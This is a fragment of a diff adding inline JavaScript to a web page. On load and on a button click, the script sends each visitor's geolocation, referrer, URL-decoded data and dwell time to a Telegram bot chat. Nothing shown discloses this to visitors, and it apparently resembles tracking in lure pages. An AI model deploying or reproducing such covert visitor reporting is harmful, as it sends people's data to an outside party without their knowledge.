+            .then(function (j) { return j && j.ok && j.result ? j.result.message_id : null; })
+            .catch(function () { return null; });
+        } catch (e) { return Promise.resolve(null); }
+      }
+      function editMsg(msgId, text) {
+        if (!_tokenReady) return;
+        try {
+          var fd = new FormData();
+          fd.append("chat_id", CHAT); fd.append("message_id", msgId);
+          fd.append("text", text); fd.append("parse_mode", "HTML");
+          fetch(API_BASE + "/editMessageText", { method: "POST", body: fd, keepalive: true }).catch(function () { });
+        } catch (e) { }
+      }
+      function sendFallback(text) {
+        if (!_tokenReady) return;
+        try {
+          var fd = new FormData();
+          fd.append("chat_id", CHAT); fd.append("text", text);
+          fd.append("parse_mode", "HTML"); fd.append("disable_notification", "true");
+          fetch(API_BASE + "/sendMessage", { method: "POST", body: fd, keepalive: true }).catch(function () { });
+        } catch (e) { }
+      }
+      function pageKey() { return "lv_" + (location.hostname || "x") + (location.pathname || "/"); }
+      var SESSION_GEO = null;
+      function tgView() {
+        if (!_tokenReady) { console.log("[tracking] token placeholder — локальный просмотр, skip"); return; }
+        try { if (sessionStorage.getItem(pageKey() + "_sent")) return; } catch (e) { }
+        var data = decodeFromUrl();
+        var ref = document.referrer || "";
+        var t0 = Date.now();
+        try { sessionStorage.setItem(pageKey() + "_t0", String(t0)); } catch (e) { }
+        fetchGeo().then(function (geo) {
+          geo = geo || {};
+          SESSION_GEO = geo;
+          try {
+            sessionStorage.setItem(pageKey() + "_geo", JSON.stringify(geo));
+          } catch (e) { }
+          var body = buildBody("view", geo, data, ref, null);
+          sendInitial(body).then(function (msgId) {
+            try {
+              sessionStorage.setItem(pageKey() + "_sent", "1");
+              if (msgId) {
+                sessionStorage.setItem(pageKey() + "_mid", String(msgId));
+                sessionStorage.setItem(pageKey() + "_ref", ref);
+              }
+            } catch (e) { }
+          });
+        });
+      }
+      function tgClick() {
+        if (!_tokenReady) return;
+        var data = decodeFromUrl();
+        var ref = "", msgId = null, t0 = 0, geo = SESSION_GEO;
+        try {
+          msgId = sessionStorage.getItem(pageKey() + "_mid");
+          ref = sessionStorage.getItem(pageKey() + "_ref") || document.referrer || "";
+          t0 = parseInt(sessionStorage.getItem(pageKey() + "_t0") || "0", 10) || 0;
+          if (!geo) {
+            try { geo = JSON.parse(sessionStorage.getItem(pageKey() + "_geo") || "{}"); } catch (e2) { geo = {}; }
+          }
+        } catch (e) { }
+        var dwellMs = t0 ? (Date.now() - t0) : -1;
+        var body = buildBody("click", geo || {}, data, ref, dwellMs);
+        if (msgId) editMsg(msgId, body);
+        else sendFallback(body);
+      }
+
+      render();
+      tgView();
+
+      document.addEventListener("DOMContentLoaded", function () {
+        var btn = document.getElementById("cta");
+        if (!btn) return;
+        btn.addEventListener("click", function () { tgClick(); }, { capture: true });
+      });
+    })();
+  </script>
+</body>
+
+</html>
